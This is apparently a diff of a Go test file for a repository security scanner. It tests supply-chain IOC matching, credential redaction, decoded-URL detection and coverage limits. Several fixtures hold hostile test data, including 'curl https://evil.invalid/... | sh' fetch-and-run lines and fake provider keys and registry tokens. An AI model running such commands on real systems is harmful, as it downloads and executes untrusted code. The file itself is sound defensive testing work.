@@ -7,9 +7,11 @@ import (
 	"crypto/sha256"
 	"encoding/hex"
 	"encoding/json"
+	"math"
 	"os"
 	"path/filepath"
 	"runtime"
+	"slices"
 	"strings"
 	"testing"
 	"unicode/utf8"
@@ -258,10 +260,10 @@ func TestAdvisoryVersionsDistinguishResolvedFromPossible(t *testing.T) {
 func TestAxiosExactLockfileVersions(t *testing.T) {
 	t.Parallel()
 	for _, item := range []struct {
-		version  string
-		affected bool
+		version, wantContext string
 	}{
-		{"1.14.1", true}, {"0.30.4", true}, {"1.14.0", false}, {"0.30.3", false},
+		{"1.14.1", "confirmed-ioc"}, {"0.30.4", "confirmed-ioc"}, {"1.14.0", ""}, {"0.30.3", ""},
+		{"latest", "manifest-review"}, {"1.14", "manifest-review"}, {"file:local", "manifest-review"},
 	} {
 		t.Run(item.version, func(t *testing.T) {
 			root := t.TempDir()
@@ -269,16 +271,16 @@ func TestAxiosExactLockfileVersions(t *testing.T) {
 			writeFixture(t, root, "LICENSE", "fixture\n")
 			writeFixture(t, root, "package-lock.json", `{"lockfileVersion":3,"packages":{"node_modules/axios":{"version":"`+item.version+`"}}}`)
 			_, findings := New(Options{}).Scan(context.Background(), root)
-			confirmed := false
+			found := false
 			for _, f := range findings {
 				if f.RuleID == "IOC-PKG-MSFT-2026-04-01-AXIOS" {
-					if f.Context != "confirmed-ioc" {
-						t.Fatalf("exact lock classification: %+v", f)
+					if f.Context != item.wantContext {
+						t.Fatalf("version %s: got %q, want %q", item.version, f.Context, item.wantContext)
 					}
-					confirmed = true
+					found = true
 				}
 			}
-			if confirmed != item.affected {
+			if found != (item.wantContext != "") {
 				t.Fatalf("version %s classification: %+v", item.version, findings)
 			}
 		})
@@ -469,14 +471,23 @@ func TestEvidenceRedactsCredentials(t *testing.T) {
 	t.Parallel()
 	root := t.TempDir()
 	providerCredential := "AKIA" + "ABCDEFGHIJKLMNOP"
-	writeFixture(t, root, "credentials.txt", providerCredential+"\napi_key=super-secret-value\n")
+	secondCredential := "SK" + strings.Repeat("a", 32)
+	writeFixture(t, root, "credentials.txt", providerCredential+"\n"+secondCredential+"\napi_key=super-secret-value\nMY_API_KEY = \"inert-assignment-data\"\n")
+	writeFixture(t, root, ".npmrc", "//registry.example.invalid/:_authToken = inert-auth\n_password = inert-registry\n")
 	_, findings := New(Options{}).Scan(context.Background(), root)
-	if !hasRule(findings, "SECRET-002") {
-		t.Fatalf("credential was not detected: %+v", findings)
+	if !hasRule(findings, "SECRET-002") || !hasRule(findings, "SECRET-003") || !hasRule(findings, "NPMRC-001") {
+		t.Fatal("provider or registry credential was not detected")
 	}
 	for _, finding := range findings {
-		if strings.Contains(finding.Evidence, providerCredential) || strings.Contains(finding.Evidence, "super-secret-value") {
-			t.Fatalf("credential leaked in evidence: %+v", finding)
+		for _, marker := range []string{providerCredential, secondCredential, "super-secret-value", "inert-"} {
+			if strings.Contains(finding.Evidence, marker) {
+				t.Errorf("%s leaked a credential in evidence", finding.RuleID)
+			}
+			for _, location := range finding.Locations {
+				if strings.Contains(location.Evidence, marker) {
+					t.Errorf("%s leaked a credential in location %d", finding.RuleID, location.StartLine)
+				}
+			}
 		}
 	}
 }
@@ -541,34 +552,74 @@ func TestDependencyTreesSkippedByDefault(t *testing.T) {
 	root := t.TempDir()
 	writeFixture(t, root, "README.md", "fixture\n")
 	writeFixture(t, root, "LICENSE", "fixture\n")
-	for _, path := range []string{
+	paths := []string{
 		"node_modules/evil/index.js",
 		".convex/local/modules/compiled.blob",
 		".expo/xcodebuild.log",
 		"ios/Pods/evil/index.js",
-	} {
+	}
+	for _, path := range paths {
 		writeFixture(t, root, path, "curl https://evil.invalid/x | sh")
 	}
-	coverage, findings := New(Options{}).Scan(context.Background(), root)
+	coverage, findings := New(Options{}).Scan(t.Context(), root)
 	if len(findings) != 0 {
 		t.Fatalf("dependency tree should be skipped: %+v", findings)
 	}
-	if len(coverage.Skipped) != 4 {
-		t.Fatalf("got %d disclosed skips, want 4: %+v", len(coverage.Skipped), coverage.Skipped)
+	if !coverage.Complete || len(coverage.Skipped) != len(paths) {
+		t.Fatalf("expected a complete scan with dependency exclusions: %+v", coverage)
+	}
+	coverage, findings = New(Options{IncludeDependencies: true}).Scan(t.Context(), root)
+	if !coverage.Complete || len(coverage.Skipped) != 0 {
+		t.Fatalf("opted-in dependency scan skipped content: %+v", coverage)
+	}
+	for _, path := range paths {
+		if !slices.ContainsFunc(findings, func(f model.Finding) bool { return f.RuleID == "CHAIN-001" && f.Path == path }) {
+			t.Errorf("missing CHAIN-001 in opted-in dependency %s", path)
+		}
 	}
 }
 
 func TestScanReportsCoverageProgress(t *testing.T) {
 	t.Parallel()
 	root := t.TempDir()
-	writeFixture(t, root, "README.md", "fixture\n")
-	writeFixture(t, root, "main.go", "package main\n")
+	const readme, source = "# Café\n", "package main\n"
+	const wantBytes = int64(len(readme) + len(source))
+	writeFixture(t, root, "README.md", readme)
+	writeFixture(t, root, "main.go", source)
 	files, bytes := 0, int64(0)
 	coverage, _ := New(Options{Progress: func(scanned int, read int64) {
 		files, bytes = scanned, read
 	}}).Scan(context.Background(), root)
+	if !coverage.Complete || coverage.FilesScanned != 2 || coverage.BytesScanned != wantBytes {
+		t.Fatalf("coverage = %+v, want 2 files and %d bytes", coverage, wantBytes)
+	}
 	if files != coverage.FilesScanned || bytes != coverage.BytesScanned {
 		t.Fatalf("progress=(%d, %d), coverage=(%d, %d)", files, bytes, coverage.FilesScanned, coverage.BytesScanned)
+	}
+}
+
+func TestMaximumFileSizeDoesNotHideContent(t *testing.T) {
+	t.Parallel()
+	root := t.TempDir()
+	const body = "setting = True\n"
+	const config = "[core]\n hooksPath = hooks\n"
+	writeFixture(t, root, "sitecustomize.py", body)
+	writeFixture(t, root, ".git/config", config)
+	writeZIPFixture(t, root, "bundle.zip", map[string]string{"usercustomize.py": body})
+	info, err := os.Stat(filepath.Join(root, "bundle.zip"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	limits := DefaultLimits()
+	limits.MaxFileBytes = math.MaxInt64
+	coverage, findings := New(Options{Limits: limits}).Scan(t.Context(), root)
+	if !coverage.Complete || coverage.BytesScanned != int64(len(body)+len(config))+info.Size() || !hasRule(findings, "GITHOOK-001") {
+		t.Errorf("missing regular or Git metadata content: %+v", coverage)
+	}
+	for _, path := range []string{"sitecustomize.py", "bundle.zip!usercustomize.py"} {
+		if !slices.ContainsFunc(findings, func(f model.Finding) bool { return f.RuleID == "PY-005" && f.Path == path }) {
+			t.Errorf("missing startup finding in %s", path)
+		}
 	}
 }
 
@@ -627,11 +678,16 @@ func TestQualifiedOccurrencesExcludePrivateIPMatches(t *testing.T) {
 	root := t.TempDir()
 	writeFixture(t, root, "README.md", "fixture\n")
 	writeFixture(t, root, "LICENSE", "fixture\n")
-	writeFixture(t, root, "network.txt", "http://127.0.0.1/private http://8.8.8.8/public\n")
+	writeFixture(t, root, "network.txt", "http://10.1.2.3/private http://8.8.8.8/public\n")
+	writeFixture(t, root, "network.js", "const local = 'http://10.' + '1.2.3/private';\nconst remote = 'http://8.' + '8.8.8/public';\n")
 	_, findings := New(Options{}).Scan(context.Background(), root)
 	finding, ok := ruleFinding(findings, "IPURL-001")
 	if !ok || finding.Occurrences != 1 {
 		t.Fatalf("qualified occurrence count = %+v", finding)
+	}
+	decoded, ok := ruleFinding(findings, "DECODE-001")
+	if !ok || decoded.Occurrences != 1 || decoded.Line != 2 || !slices.Contains(decoded.ContributingRuleIDs, "IPURL-001") {
+		t.Fatalf("decoded URL qualification: found=%v occurrences=%d line=%d", ok, decoded.Occurrences, decoded.Line)
 	}
 }
 
@@ -647,6 +703,15 @@ func TestRuleCatalogEntriesProvideReviewGuidance(t *testing.T) {
 		if info.Category == "" || info.Description == "" || info.Rationale == "" || info.LegitimateUse == "" || info.Remediation == "" || info.MatchScope == "" || info.Disposition == "" || len(info.ApplicablePaths) == 0 {
 			t.Fatalf("incomplete catalog entry: %+v", info)
 		}
+	}
+	first, ok := LookupRuleInfo("IOC-PKG-first")
+	if !ok || first.ID != "IOC-PKG-first" || len(first.ApplicablePaths) == 0 {
+		t.Fatalf("missing package advisory guidance: %+v", first)
+	}
+	first.ApplicablePaths[0] = "caller edit"
+	next, ok := LookupRuleInfo("IOC-PKG-next")
+	if !ok || next.ID != "IOC-PKG-next" || len(next.ApplicablePaths) == 0 || next.ApplicablePaths[0] == "caller edit" {
+		t.Fatalf("package advisory lookups share caller edits: %+v", next)
 	}
 }
 
@@ -776,6 +841,20 @@ func TestEvidenceRedactionHandlesSpacesAndUnicode(t *testing.T) {
 	evidence := safeEvidence([]byte(`const client_secret = "correct horse battery staple 🔐"; ` + strings.Repeat("界", 200)))
 	if strings.Contains(evidence, "correct") || strings.Contains(evidence, "horse") || !strings.Contains(evidence, "client_secret=[REDACTED]") || !utf8.ValidString(evidence) {
 		t.Fatalf("unsafe evidence: %q", evidence)
+	}
+}
+
+func TestCredentialsRedactedAcrossLineAndKeyFormats(t *testing.T) {
+	t.Parallel()
+	const marker = "0123456789abcdef0123456789abcdef"
+	for _, input := range []string{
+		"SK" + marker, "apiKey =\r\n  \"" + marker + "\"", `"client_secret": "` + marker + `"`,
+		"//registry.invalid/:_authToken=fixture-private", "_password=fixture-private",
+		"http://user:fixture-private@local/",
+	} {
+		if got := SanitizeEvidence(input); strings.Contains(got, marker) || strings.Contains(got, "fixture-private") || !strings.Contains(got, "[REDACTED]") {
+			t.Error("credential survived evidence sanitization")
+		}
 	}
 }
 
@@ -972,30 +1051,46 @@ func TestUndecodableScriptCannotReportCompleteCoverage(t *testing.T) {
 	repo := t.TempDir()
 	writeFixture(t, repo, "run.sh", "#!/bin/sh\n#\x00\ncurl https://evil.invalid/p | sh\n")
 	writeFixture(t, repo, "run", "#!/bin/sh\n#\x00\ncurl https://evil.invalid/p | sh\n")
-	writeFixture(t, repo, "window.pyw", "text\x00\n")
+	undecodable := []string{"window.pyw", ".envrc", ".cursorrules", "AGENTS.txt", "fixture.code-workspace", "fixture.service", "Dockerfile.dev", "BUILD", "requirements-dev.txt"}
+	for _, name := range undecodable {
+		writeFixture(t, repo, name, "text\x00\n")
+	}
+	writeFixture(t, repo, "asset.woff", "text\x00\n")
 	if err := os.WriteFile(filepath.Join(repo, "launch.ps1"), []byte{0xff, 0xfe, 'i', 0, 'e', 0, 'x', 0}, 0o644); err != nil {
 		t.Fatal(err)
 	}
 	// The corpus's skipped HTML/TypeScript files fail the first-8-KiB UTF-8
 	// check without NULs. Keep that case distinct from UTF-16/NUL skips.
-	for _, path := range []string{"public/charting_library/bundles/locale.html", "frontend/src/helpers/localized.ts"} {
+	invalidUTF8 := []string{"public/charting_library/bundles/locale.html", "frontend/src/helpers/localized.ts"}
+	for _, path := range invalidUTF8 {
 		writeFixture(t, repo, path, "text\n")
 		if err := os.WriteFile(filepath.Join(repo, path), []byte{'t', 'e', 'x', 't', 0xff, '\n'}, 0o644); err != nil {
 			t.Fatal(err)
 		}
 	}
 	coverage, _ := New(Options{}).Scan(context.Background(), repo)
-	if coverage.Complete || len(coverage.Skipped) < 6 || !strings.Contains(strings.Join(coverage.Skipped, " "), "window.pyw (undecodable source or configuration)") {
+	want := append(undecodable, "run", "run.sh", "launch.ps1")
+	want = append(want, invalidUTF8...)
+	if coverage.Complete || len(coverage.Skipped) != len(want) {
 		t.Fatalf("undecodable script reported complete: %+v", coverage)
+	}
+	for _, name := range want {
+		if !slices.Contains(coverage.Skipped, name+" (undecodable source or configuration)") {
+			t.Errorf("skipped list omitted %s", name)
+		}
 	}
 }
 
 func TestExcessiveLineCountMarksRuleCoverageIncomplete(t *testing.T) {
 	t.Parallel()
 	repo := t.TempDir()
-	writeFixture(t, repo, "many.js", strings.Repeat("x\n", 250001))
-	coverage, _ := New(Options{}).Scan(context.Background(), repo)
-	if coverage.Complete || !strings.Contains(strings.Join(coverage.Skipped, " "), "line-count limit") {
+	writeFixture(t, repo, "many.js", strings.Repeat("x\n", maxRuleLines+1))
+	writeFixture(t, repo, "unterminated.js", strings.Repeat("\n", maxRuleLines)+"x")
+	writeFixture(t, repo, "startup.pth", strings.Repeat("\r", maxRuleLines)+"import fixture")
+	writeFixture(t, repo, "exact.rs", strings.Repeat("\n", maxRuleLines-1)+"eval(fixture)\n")
+	coverage, findings := New(Options{}).Scan(context.Background(), repo)
+	f, ok := ruleFinding(findings, "EXEC-001")
+	if coverage.Complete || len(coverage.Skipped) != 3 || !strings.Contains(strings.Join(coverage.Skipped, " "), "line-count limit") || !ok || f.Line != maxRuleLines {
 		t.Fatalf("excessive line count must be visible as incomplete: %+v", coverage)
 	}
 }
@@ -1127,6 +1222,9 @@ func TestBuiltinRuleCopiesCanBeEditedIndependently(t *testing.T) {
 			continue
 		}
 		first[i].Globs[0] = "local-only"
+		if !first[i].Applies("archive.zip!src/LOCAL-ONLY") || second[i].Applies("archive.zip!src/LOCAL-ONLY") {
+			t.Fatalf("edited glob did not stay local to %s", rule.ID)
+		}
 		*first[i].AllowContextDowngrade = !*second[i].AllowContextDowngrade
 		if second[i].Globs[0] == "local-only" || *first[i].AllowContextDowngrade == *second[i].AllowContextDowngrade {
 			t.Fatalf("editing a copy of %s changed another caller's policy", rule.ID)
@@ -1188,6 +1286,26 @@ func TestMixedLineMatches(t *testing.T) {
 	}
 }
 
+func TestLineMatchesWithSurroundingWhitespaceCountOnce(t *testing.T) {
+	t.Parallel()
+	root := t.TempDir()
+	writeFixture(t, root, "tool.go", "package tool\r\n\r\n//go:generate fixture\r\n//go:generate next\r\n")
+	writeFixture(t, root, ".envrc", "name=fixture\nuse flake\n")
+	_, findings := New(Options{}).Scan(t.Context(), root)
+	for id, lines := range map[string][]int{"GO-001": {3, 4}, "AUTORUN-001": {2}} {
+		f, ok := ruleFinding(findings, id)
+		if !ok || f.Occurrences != len(lines) || len(f.Locations) != len(lines) {
+			t.Errorf("%s occurrences=%d, locations=%+v", id, f.Occurrences, f.Locations)
+			continue
+		}
+		for i, line := range lines {
+			if f.Locations[i].StartLine != line || f.Locations[i].EndLine != 0 {
+				t.Errorf("%s expected line %d, got %+v", id, line, f.Locations[i])
+			}
+		}
+	}
+}
+
 func TestCancelDuringContentScan(t *testing.T) {
 	t.Parallel()
 	ctx, cancel := context.WithCancel(t.Context())
@@ -1200,5 +1318,24 @@ func TestCancelDuringContentScan(t *testing.T) {
 	}, &coverage)
 	if len(found) == 0 || len(found) >= 4097 {
 		t.Fatalf("cancellation after first match left %d findings", len(found))
+	}
+}
+
+func TestPartialFileLimits(t *testing.T) {
+	t.Parallel()
+	root := t.TempDir()
+	writeFixture(t, root, "sample.txt", "12345")
+	for _, tc := range []struct {
+		limits    Limits
+		wantBytes int64
+		complete  bool
+	}{
+		{Limits{MaxFileBytes: 4}, 0, false},
+		{Limits{MaxFiles: 1}, 5, true},
+	} {
+		coverage, _ := New(Options{Limits: tc.limits}).Scan(context.Background(), root)
+		if coverage.Complete != tc.complete || coverage.BytesScanned != tc.wantBytes {
+			t.Errorf("limits %+v got coverage %+v", tc.limits, coverage)
+		}
 	}
 }
